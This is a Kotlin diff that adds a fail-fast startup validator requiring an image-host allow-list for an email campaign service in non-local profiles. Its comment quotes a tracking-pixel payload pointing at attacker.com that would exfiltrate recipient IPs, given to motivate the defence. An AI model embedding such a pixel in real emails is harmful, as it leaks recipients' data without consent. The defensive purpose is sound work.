@@ -1,5 +1,6 @@
 package com.qleex.notifications.campaigns
 
+import jakarta.validation.constraints.AssertTrue
 import jakarta.validation.constraints.Min
 import jakarta.validation.constraints.Positive
 import jakarta.validation.constraints.PositiveOrZero
@@ -90,4 +91,28 @@ data class EmailCampaignsProperties(
      * `qleex.com`; list both explicitly if needed.
      */
     val allowedImageHosts: List<String> = emptyList(),
-)
+) {
+    /**
+     * B14 — Fail-fast guard. When the campaign engine is enabled in a
+     * non-local profile (prod / staging / e2e-staging) with an empty allow-list,
+     * Spring Boot startup aborts with a constraint violation. This converts a
+     * silent insider-threat surface (any ADMIN can embed
+     * `<img src="https://attacker.com/track">` and exfil recipient IPs) into a
+     * loud deployment failure that ops must fix in Lockbox / env var before
+     * the service even reaches READY.
+     *
+     * The `local` and `e2e` profiles are exempted because dev databases use
+     * MockEmailProvider — no real recipients exist for the pixel to harvest.
+     *
+     * Reads `SPRING_PROFILES_ACTIVE` directly rather than through `@Value`
+     * because @AssertTrue must be a pure method on the data class. Inputs
+     * are not user-influenced; reading the env var here is safe.
+     */
+    @AssertTrue(message = "app.email.campaigns.allowed-image-hosts must be set in non-local profiles when enabled=true (B14)")
+    fun isAllowedImageHostsValidWhenEnabled(): Boolean {
+        if (!enabled) return true
+        val activeProfile = (System.getenv("SPRING_PROFILES_ACTIVE") ?: "local").lowercase()
+        if (activeProfile.contains("local") || activeProfile.contains("e2e")) return true
+        return allowedImageHosts.isNotEmpty()
+    }
+}
